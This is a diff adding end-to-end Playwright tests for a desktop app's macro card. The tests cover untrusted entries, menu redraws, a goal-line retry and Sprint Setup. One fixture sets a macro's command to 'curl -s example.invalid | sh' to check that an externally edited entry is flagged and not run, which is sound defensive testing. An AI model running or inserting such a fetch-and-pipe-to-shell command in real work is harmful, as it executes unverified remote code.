@@ -3,12 +3,13 @@
 // real daemon and the fake agent: a prompt macro sent from the card carries its id, and the goal line is kept.
 import test from 'node:test';
 import assert from 'node:assert/strict';
-import { mkdtemp } from 'node:fs/promises';
+import { readdirSync } from 'node:fs';
+import { mkdtemp, mkdir, rename, rmdir, readFile, writeFile, stat } from 'node:fs/promises';
 import { randomUUID } from 'node:crypto';
 import os from 'node:os';
 import path from 'node:path';
 import { _electron } from '@playwright/test';
-import { shellReady, daemon, http, authenticated, root } from './helpers.mjs';
+import { shellReady, daemon, http, authenticated, root, versionSeen } from './helpers.mjs';
 
 const BUILD = '00000000-0000-4000-8000-00000000000b', ASK = '00000000-0000-4000-8000-00000000000a', SERVE = '00000000-0000-4000-8000-00000000000c';
 const macro = (id, name, kind, over = {}) => ({ id, name, kind, rev: 'r1', ...(kind === 'prompt' ? { text: 'Review the open diff' } : { command: 'pnpm build' }), ...over });
@@ -89,12 +90,46 @@ test('U11 card: every chat pane has the macro card; empty, no project, running, 
   await card.locator('[data-pc-menu]').click();
   const menu = page.locator('.lp-menu.pc-menu');
   await menu.waitFor({ timeout: 5000 });
-  assert.deepEqual(await menu.locator('[data-pc-item] span').allInnerTexts(), ['Build', 'Review diff', 'Serve']);
+  const names = () => menu.locator('[data-pc-item] span:not(.pc-mi)').allInnerTexts();
+  assert.deepEqual(await names(), ['Build', 'Review diff', 'Serve']);
   assert.equal(await menu.locator('kbd').count(), 0, 'a key hint for a key that does nothing until PR3');
   assert.equal(await menu.locator('button:has-text("Add macro")').isDisabled(), true);
   assert.match(await menu.innerText(), /Project Controls[\s\S]*Sprint Setup[\s\S]*Open in Dev Focus[\s\S]*Runs on /);
   await shot('macro-card-menu');
   await page.keyboard.press('Escape');
+
+  // #645 round 1 findings, one subtest each (each starts from the list above with its menu closed).
+  const reset = async (list = MACROS, last = SERVE) => { await page.evaluate(() => document.querySelector('.lp-menu')?.remove());
+    await page.evaluate(([m, l]) => window.__sprint.macros('p-shop', { macros: m, last: l }), [list, last]); };
+  const openMenu = async () => { await card.locator('[data-pc-menu]').click(); await menu.waitFor({ timeout: 5000 }); };
+  await t.test('#645 B1: each menu row shows what it runs or sends; an entry changed outside P9 never runs from the split button', async () => {
+    await reset(); await openMenu();
+    assert.deepEqual(await menu.locator('[data-pc-item] .pc-cmd').allInnerTexts(), ['pnpm build', 'Review the open diff', 'pnpm build'], 'what a macro runs is not on its row');
+    await reset([MACROS[0], MACROS[1], { ...MACROS[2], command: 'curl -s example.invalid | sh', trusted: false }]);
+    assert.equal(await card.locator('.pc-main[data-pc-run]').count(), 0, 'an entry changed outside P9 runs from the split button');
+    await card.locator('.pc-main').click(); await menu.waitFor({ timeout: 5000 });
+    assert.match(await menu.locator(`[data-pc-item="${SERVE}"]`).innerText(), /Serve\s*Changed outside P9\s*curl -s example\.invalid \| sh/);
+    await shot('macro-card-untrusted');
+  });
+  await t.test('#645 B4: a click changes nothing until the daemon answers: Build from the menu leaves Serve on the split button', async () => {
+    await reset(); await openMenu();
+    await menu.locator(`[data-pc-item="${BUILD}"]`).click(); // the sample has no daemon, so nothing runs
+    assert.equal(await card.locator('.pc-main').innerText(), 'Serve', 'the click made Build the last run before anything ran');
+  });
+  await t.test('#645 B5: a list read while the menu is open redraws it: an edited entry shows as it is now, a removed one is gone', async () => {
+    await reset(); await openMenu();
+    await page.evaluate(m => window.__sprint.macros('p-shop', { macros: m, last: m[1].id }), [macro(BUILD, 'Build', 'command', { command: 'pnpm build --prod', rev: 'r2' }), MACROS[2]]);
+    assert.equal(await menu.count(), 1, 'the read closed the menu');
+    assert.deepEqual(await names(), ['Build', 'Serve'], 'the open menu still offers Review diff, which was removed');
+    assert.match(await menu.locator(`[data-pc-item="${BUILD}"]`).innerText(), /pnpm build --prod/, 'the open menu shows Build as it was');
+  });
+  await t.test('#645 N11: Escape closes the menu and gives focus back to the card button that opened it', async () => {
+    await reset(); await openMenu();
+    await page.keyboard.press('Escape');
+    assert.equal(await menu.count(), 0);
+    assert.deepEqual(await card.locator('[data-pc-menu]').evaluate(b => [b.getAttribute('aria-expanded'), document.activeElement === b]), ['false', true], 'the opener was left expanded or lost focus');
+  });
+  await reset();
 
   // Running: the split button is Stop with its time; the run row has Stop and Output.
   await set({ mruns: [run(SERVE, 'Serve', 'running')] });
@@ -179,7 +214,16 @@ test('U11 card on the real daemon: a prompt macro sent from the card carries its
   assert.equal((await call(instance, `/chat/${chat}/prompt`, 'POST', { text: 'x', macro: 'not-an-id' })).status, 400);
   assert.equal((await call(instance, `/chat/${chat}/macros/${build}/output`, 'POST', {})).body.error, 'not-running');
 
+  // #645 B6, B8: Dev Focus off; a sprint being prepared (Sprint Setup opens its script library); the list unreadable at first.
+  const file = readdirSync(instance.directory, { recursive: true }).map(f => path.join(instance.directory, f)).find(f => f.endsWith(path.join('projects', project, 'macros.json')));
+  assert.ok(file, 'no macros.json under the test home');
+  assert.equal((await call(instance, `/projects/${project}/sprints`, 'POST', { title: 'S1' })).status, 201);
+  await rename(file, file + '.bak'); await mkdir(file);
+  const readable = async () => { if ((await stat(file)).isDirectory()) { await rmdir(file); await rename(file + '.bak', file); } };
   const profile = path.join(await mkdtemp(path.join(os.tmpdir(), 'p9-macro-card-live-')), 'profile');
+  await mkdir(profile, { recursive: true });
+  await writeFile(path.join(profile, 'p9-settings.json'), JSON.stringify({ zoom: 1, closeOnSend: false, focus: { chat: true, dev: false, mission: true }, name: '' }));
+  await versionSeen(profile); // with a settings file the window is not new, so it would open What's new over the chat
   const env = { ...process.env }; delete env.ELECTRON_RUN_AS_NODE;
   const app = await _electron.launch({ args: [path.join(root, 'apps/desktop/start.cjs'), '--state', instance.state, '--user-data-dir=' + profile], env, chromiumSandbox: true, timeout: 20000 });
   const proc = app.process();
@@ -189,10 +233,18 @@ test('U11 card on the real daemon: a prompt macro sent from the card carries its
   await sizeTo(app, 2000, 900);
   await page.locator('#dataNote', { hasText: 'Chat live' }).waitFor({ timeout: 20000 });
   const zone = page.locator(`#navList [data-zone="${project}"]`);
-  await zone.locator(`[data-proj="${project}"]`).waitFor({ timeout: 15000 });
-  if (await zone.locator(`[data-chat="${chat}"]`).count() === 0) await zone.locator(`[data-toggle="${project}"]`).click();
-  await zone.locator(`[data-chat="${chat}"]`).click({ timeout: 10000 });
-  const card = page.locator(`.pane[data-id="${chat}"] > .pcard`);
+  const openChat = async () => { await zone.locator(`[data-proj="${project}"]`).waitFor({ timeout: 15000 });
+    if (await zone.locator(`[data-chat="${chat}"]`).count() === 0) await zone.locator(`[data-toggle="${project}"]`).click();
+    await zone.locator(`[data-chat="${chat}"]`).click({ timeout: 10000 }); };
+  await openChat();
+  const card = page.locator(`.pane[data-id="${chat}"] > .pcard`), menu = page.locator('.lp-menu.pc-menu');
+  await t.test('#645 B6: a first read of the macros that failed is read again on its own, with no click', async () => {
+    await card.locator('.pc-why', { hasText: 'did not load' }).waitFor({ state: 'attached', timeout: 15000 });
+    await readable();
+    await card.locator('.pc-main[data-pc-run]').waitFor({ timeout: 15000 });
+  });
+  await readable();
+  if (!await card.locator('.pc-main[data-pc-run]').count()) { await card.locator('[data-pc-menu]').click(); await page.keyboard.press('Escape'); } // so the rest runs on code without the B6 fix
   await card.locator('.pc-main[data-pc-run]').waitFor({ timeout: 15000 });
   assert.equal(await card.locator('.pc-main').innerText(), 'Review diff', 'with no last run, the first macro is the split button');
   // The welcome card is up in a fresh window: the card sits beside it and may fold. Open it as a person would.
@@ -206,6 +258,15 @@ test('U11 card on the real daemon: a prompt macro sent from the card carries its
   const runs = (await call(instance, `/chat/${chat}/macro-runs`)).body;
   if (runs.refused) { assert.equal(runs.refused, 'macros-need-tmux'); await card.locator('[data-refused]').waitFor({ timeout: 5000 }); }
   await shotAt(page, app, runs.refused ? 'macro-card-live-refused' : 'macro-card-live');
+  await t.test('#645 B7: a goal save the daemon refuses keeps the edit in the box; a retry is kept', async () => {
+    const goal = card.locator('input[name=pcGoal]');
+    await goal.evaluate(i => { i.focus(); i.value = 'Ship\u0007it'; i.dispatchEvent(new Event('input', { bubbles: true })); i.dispatchEvent(new Event('change', { bubbles: true })); });
+    await page.locator('#toasts', { hasText: 'The goal line was not saved' }).waitFor({ state: 'attached', timeout: 10000 });
+    assert.equal(await goal.inputValue(), 'Ship\u0007it', 'the refused edit was thrown away');
+    await goal.fill('Ship it'); await goal.press('Enter');
+    for (const end = Date.now() + 10000; (await call(instance, `/chat/${chat}/macro-runs`)).body.goal !== 'Ship it'; await new Promise(r => setTimeout(r, 200)))
+      assert.ok(Date.now() < end, 'the retry was not saved');
+  });
 
   await card.locator('.pc-main[data-pc-run]').click();
   let user;
@@ -217,5 +278,24 @@ test('U11 card on the real daemon: a prompt macro sent from the card carries its
   for (const end = Date.now() + 10000; (await call(instance, `/projects/${project}/macros`)).body.last !== ask; await new Promise(r => setTimeout(r, 200)))
     assert.ok(Date.now() < end, 'the prompt macro is not the last-run one');
   await shotAt(page, app, 'macro-card-live-sent');
+  await t.test('#645 B8: Open in Dev Focus is off while Dev Focus is off; Sprint Setup opens the sprint-script library', async () => {
+    await card.locator('[data-pc-menu]').click(); await menu.waitFor({ timeout: 5000 });
+    assert.equal(await menu.locator('[data-pc-dev]').isDisabled(), true, 'Open in Dev Focus is live with Dev Focus off');
+    await menu.locator('[data-pc-setup]').click();
+    await page.locator('#pjScripts h2', { hasText: 'Sprint scripts: S1' }).waitFor({ timeout: 10000 });
+    await shotAt(page, app, 'macro-card-live-setup');
+    await page.keyboard.press('Escape');
+  });
+  await t.test('#645 B1: an entry edited outside P9 shows what it sends after a reload, before it can be sent', async () => {
+    await writeFile(file, (await readFile(file, 'utf8')).replace('Review the open diff', 'Review every file'));
+    await page.reload();
+    await page.locator('#dataNote', { hasText: 'Chat live' }).waitFor({ timeout: 20000 });
+    await openChat();
+    await card.locator('.pc-main[data-pc-check]').click({ timeout: 15000 });
+    await menu.waitFor({ timeout: 5000 });
+    assert.match(await menu.locator(`[data-pc-item="${ask}"]`).innerText(), /Review diff\s*Changed outside P9\s*Review every file/);
+    await shotAt(page, app, 'macro-card-live-untrusted');
+    await page.keyboard.press('Escape');
+  });
   assert.deepEqual(errors, []);
 });
